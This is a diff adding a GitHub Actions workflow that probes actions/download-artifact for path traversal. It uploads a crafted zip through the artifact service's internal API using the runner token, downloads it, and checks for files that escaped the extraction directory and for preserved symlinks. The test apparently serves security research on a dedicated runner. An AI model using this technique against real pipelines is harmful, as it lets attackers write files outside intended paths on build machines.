@@ -1,0 +1,60 @@
+name: artifact-probe2-crafted
+on: [push]
+permissions: {}
+jobs:
+  upload-crafted:
+    runs-on: sec-research
+    steps:
+      - run: |
+          echo "RESULTS_URL set: ${ACTIONS_RESULTS_URL:+yes}"
+          echo "RUNTIME_TOKEN set: ${ACTIONS_RUNTIME_TOKEN:+yes}"
+      - name: upload crafted zip via artifact service
+        run: |
+          python3 - <<'PYEOF'
+          import json, os, hashlib, urllib.request
+
+          base = os.environ["ACTIONS_RESULTS_URL"].rstrip("/") + "/twirp/github.actions.results.api.v1.ArtifactService/"
+          tok = os.environ["ACTIONS_RUNTIME_TOKEN"]
+          name = "crafted-evil"
+          zdata = open("/tmp/crafted.zip", "rb").read()
+
+          def post(ep, body):
+              req = urllib.request.Request(base + ep, data=json.dumps(body).encode(),
+                  headers={"Authorization": "Bearer " + tok, "Content-Type": "application/json"})
+              with urllib.request.urlopen(req, timeout=60) as r:
+                  return json.loads(r.read().decode())
+
+          c = post("CreateArtifact", {"name": name, "version": 4})
+          print("CreateArtifact:", c)
+          url = c["signedUploadUrl"]
+
+          req = urllib.request.Request(url, data=zdata, method="PUT", headers={
+              "x-ms-blob-type": "BlockBlob",
+              "Content-Length": str(len(zdata)),
+          })
+          with urllib.request.urlopen(req, timeout=120) as r:
+              print("PUT blob:", r.status)
+
+          h = hashlib.sha256(zdata).hexdigest()
+          f = post("FinalizeArtifact", {"name": name, "size": str(len(zdata)), "hash": "sha256:" + h})
+          print("FinalizeArtifact:", f)
+          PYEOF
+  download-crafted:
+    needs: upload-crafted
+    runs-on: sec-research
+    steps:
+      - run: |
+          set -x
+          rm -rf /tmp/sec-artifact-lab2 && mkdir -p /tmp/sec-artifact-lab2/escape-target
+      - uses: actions/download-artifact@v4
+        with:
+          name: crafted-evil
+          path: /tmp/sec-artifact-lab2/extract
+      - run: |
+          set -x
+          echo "=== extract tree:"; find /tmp/sec-artifact-lab2/extract -exec ls -ld {} \; 2>/dev/null
+          echo "=== escapes? :"
+          ls -la /tmp/sec-artifact-lab2/ 2>/dev/null
+          ls -la /tmp/crafted-escape.txt /tmp/sec-artifact-lab2/crafted-escape.txt /tmp/sec-artifact-lab2/abs-escape.txt /tmp/sec-artifact-lab2/escape-target/ 2>/dev/null
+          find /tmp/sec-artifact-lab2 -name "*escape*" -o -name "pwned*" 2>/dev/null
+          echo "=== symlink check:"; [ -L /tmp/sec-artifact-lab2/extract/crafted-link ] && echo "SYMLINK PRESERVED" || echo "no symlink"
